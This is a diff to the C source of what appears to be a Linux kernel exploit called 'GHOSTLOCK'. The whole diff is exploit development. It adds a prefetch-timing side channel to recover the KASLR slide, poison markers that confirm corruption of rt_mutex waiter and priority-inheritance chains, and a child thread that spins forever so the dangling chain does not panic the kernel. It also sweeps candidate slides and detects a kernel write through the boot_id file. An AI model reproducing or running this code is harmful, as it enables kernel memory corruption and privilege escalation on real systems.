@@ -362,6 +362,39 @@ static uint64_t slide_perf_find_slide(void)
     return best;
 }
 
+/* Best-of-4 burst: the retry self-installs the TLB entry on a *mapped*
+ * page, so this measures mapped-ness rather than hotness. */
+static uint64_t slide_prefetch_best(uint64_t va)
+{
+    uint64_t best = ~0ULL;
+    for (int r = 0; r < 4; r++) {
+        uint64_t t = slide_prefetch_first(va);
+        if (t < best)
+            best = t;
+    }
+    return best;
+}
+
+/* GHOSTLOCK_DIAG=1: dump raw per-slot data for the vmalloc/image region so
+ * the slide can be reasoned about offline: mapped-ness (best-of-4) and the
+ * three anchor first-touch timings for every 2MB hypothesis. */
+static void slide_diag_dump(void)
+{
+    const uint64_t hi = VMEMMAP_START - 0x4100000ULL;
+    /* grid MUST start at _text: the link address is 0x80000 into its 2MB
+     * block, so a region-aligned grid never probes the image anchors. */
+    for (uint64_t va = KIMAGE_TEXT_BASE; va < hi; va += 0x200000ULL) {
+        uint64_t m = slide_prefetch_best(va + 0x100000ULL);
+        uint64_t a = slide_prefetch_first(va + 0x2000ULL);
+        uint64_t b = slide_prefetch_first(va + 0x1980000ULL);
+        uint64_t c = slide_prefetch_first(va + 0x2b87000ULL);
+        pr_info("DIAG %016llx m=%llu a=%llu b=%llu c=%llu\n",
+                (unsigned long long)va, (unsigned long long)m,
+                (unsigned long long)a, (unsigned long long)b,
+                (unsigned long long)c);
+    }
+}
+
 static uint64_t slide_oracle_find_slide(void)
 {
     /* Grid-A image-base rule (run-11..13 lessons): probe the +0x2000 page
@@ -513,6 +546,10 @@ static void slide_stamp_build(int k) {
     q[7] = 0xdead0000ULL;    /* alignment probe: the walk's trylock on
                               * waiter->lock faults here iff the stamp
                               * really lands on the lock field */
+  if (getenv("GHOSTLOCK_POISON_P"))
+    q[0] = q[3] = 0xdead0000ULL;  /* erase probe: W1 stores P, then W2's
+                                   * read of *(P+0x10) faults iff the erase
+                                   * really ran on this node */
   if (getenv("GHOSTLOCK_POISON_TASK"))
     q[6] = 0xdead0000ULL;    /* probe: step [9] wake_up_process(task)
                               * faults iff the walk reaches [9] */
@@ -672,7 +709,10 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
         int sched_ok = atomic_load(&slide_consume_sched_ok) + 1;
         atomic_store(&slide_consume_sched_ok, sched_ok);
       }
-      atomic_store(&slide_stamp_hold, 0);
+      /* KEEP the stamper frozen (hold stays 1): the task's pi_blocked_on
+       * still points at the waiter, so any later walk reads these fields;
+       * letting the loop re-stamp makes that walk read torn values (the
+       * post-fire panics). The waiter thread spins in userspace instead. */
       if (stext) {
         break;
       }
@@ -940,9 +980,12 @@ void slide_child_leak_stext(void) {
    * nothing dangles; 0/1 = requeue succeeded (no cycle seen). */
   pr_info("slide child requeue ret=%ld errno=%d\n", rq_ret, errno);
 
-  /* Park until the waiter's stamp loop _exit()s the process (fallback
-   * timeout so a failed race does not hang the attempt forever). */
-  sleep(15);
+  /* Park syscall-free instead of exiting: do_exit would tear down the
+   * dangling pi chain and panic the boot, which would end a slide sweep.
+   * The parent observes the write through /proc/sys/kernel/random/boot_id. */
+  for (;;) {
+    __asm__ volatile("yield" ::: "memory");
+  }
 }
 
 /* round-3: direct KASLR leak via /proc/kallsyms (safe; works when addresses
@@ -1010,6 +1053,10 @@ int slide_leak_kernel_base(void) {
   if (slide_leak_from_kallsyms() || slide_leak_from_dmesg()) {
     return 1;
   }
+  if (getenv("GHOSTLOCK_DIAG")) {
+    slide_diag_dump();
+    return 0;
+  }
   {
     const char *fs = getenv("GHOSTLOCK_SLIDE");
     if (fs) {
@@ -1045,7 +1092,8 @@ int slide_leak_kernel_base(void) {
              (unsigned long long)(SLIDE_READ_PAIR_IMAGE + slide_slide),
              (unsigned long long)(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + slide_slide));
 #endif
-  for (int attempt = 1; attempt <= SLIDE_MAX_ATTEMPTS; attempt++) {
+  int max_attempts = getenv("GHOSTLOCK_TRY") ? 32 : SLIDE_MAX_ATTEMPTS;
+  for (int attempt = 1; attempt <= max_attempts; attempt++) {
 #ifdef SLIDE_MIRROR_MODE
     /* z3q: the walk only dereferences fake_lock as an all-zero empty
      * rt_mutex, so the .bss tail hole (slid along with the image) stands
@@ -1066,6 +1114,24 @@ int slide_leak_kernel_base(void) {
      * readback happens HERE, in the parent, after the child is reaped. */
     slide_capture_stock_bootid();
 
+    const char *try_list = getenv("GHOSTLOCK_TRY");
+    if (try_list && attempt > 1) {
+      /* one candidate per attempt, comma separated, same boot */
+      char buf[512];
+      snprintf(buf, sizeof(buf), "%s", try_list);
+      char *tok = strtok(buf, ",");
+      for (int skip = 1; tok && skip < attempt; skip++)
+        tok = strtok(NULL, ",");
+      if (!tok) {
+        pr_warning("slide sweep: list exhausted at attempt %d\n", attempt);
+        return 0;
+      }
+      slide_slide = (uint64_t)strtoll(tok, NULL, 16);
+      kaslr_base = KIMAGE_TEXT_BASE + slide_slide;
+      kaslr_slide = slide_slide;
+      pr_warning("slide sweep: attempt %d slide=%016llx\n", attempt,
+                 (unsigned long long)slide_slide);
+    }
     pid_t child = SYSCHK(fork());
     if (child == 0) {
       disable_rseq_for_thread();
@@ -1074,10 +1140,37 @@ int slide_leak_kernel_base(void) {
       _exit(1);
     }
 
+    /* Poll the readback while the child runs: the fire is synchronous, so
+     * a landed W1 shows up within ~1s, and a later panic must not cost us
+     * the observation. */
+    uint64_t stext = 0;
+    int polls = getenv("GHOSTLOCK_TRY") ? 22 : 50;
+    for (int poll = 0; poll < polls && !stext; poll++) {
+      usleep(100000);
+      stext = slide_read_stext();
+    }
+    if (stext) {
+      int status0 = 0;
+      (void)waitpid(child, &status0, WNOHANG);
+      kaslr_base = stext;
+      kaslr_slide = kaslr_base - KIMAGE_TEXT_BASE;
+      kaslr_done = 1;
+      pr_success("slide-kaslr-ok pid=%d base=%016llx slide=%016llx\n",
+                 getpid(), (unsigned long long)kaslr_base,
+                 (unsigned long long)kaslr_slide);
+      return 1;
+    }
+
+    if (getenv("GHOSTLOCK_TRY")) {
+      int st0 = 0;
+      (void)waitpid(child, &st0, WNOHANG);
+      pr_warning("slide sweep: attempt %d no write, next\n", attempt);
+      continue;
+    }
     int status = 0;
     SYSCHK(waitpid(child, &status, 0));
 
-    uint64_t stext = slide_read_stext();
+    stext = slide_read_stext();
     if (!stext) {
       pr_warning("slide attempt %d failed (child status=%d, boot_id "
                  "unchanged)\n", attempt, status);
